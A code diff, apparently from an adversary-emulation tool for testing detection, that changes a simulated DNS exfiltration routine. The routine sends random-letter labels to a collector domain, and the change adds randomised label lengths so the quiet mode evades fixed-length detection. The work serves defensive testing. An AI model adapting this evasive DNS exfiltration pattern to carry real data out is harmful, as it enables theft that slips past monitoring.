@@ -147,22 +147,30 @@ def web_beacon(targets, rng, version):
     return {"beacons": beats, "interval_seconds": base, "jittered": jitter > 0, "dest_ports": [80]}
 
 
-def dns_exfil(targets, rng, version):
+def dns_exfil(targets, rng, version, vary_length=False):
     """T1048.003 Exfiltration Over Unencrypted Non-C2 Protocol (T1071.004 DNS related).
 
     Harmless: the "data" is random letters inside DNS names sent to the collector.
+    Set vary_length=True in quiet mode to avoid fixed 8-character labels.
     """
     if version == LOUD:
         queries, label_length, gap = 30, 40, 0.0
     else:
         queries, label_length, gap = 6, 8, rng.uniform(10, 25)
     alphabet = string.ascii_lowercase + string.digits
+    lengths = []
     for _ in range(queries):
-        label = "".join(rng.choice(alphabet) for _ in range(label_length))
+        size = rng.randint(6, 24) if (vary_length and version != LOUD) else label_length
+        lengths.append(size)
+        label = "".join(rng.choice(alphabet) for _ in range(size))
         wire.dns_query(targets.dns_ip, f"{label}.{targets.exfil_domain}")
         if gap:
             wire.sleep(gap)
-    return {"queries": queries, "label_length": label_length, "dest_ports": [53]}
+    return {
+        "queries": queries,
+        "label_length": lengths if vary_length else label_length,
+        "dest_ports": [53],
+    }
 
 
 ATTACKS = {
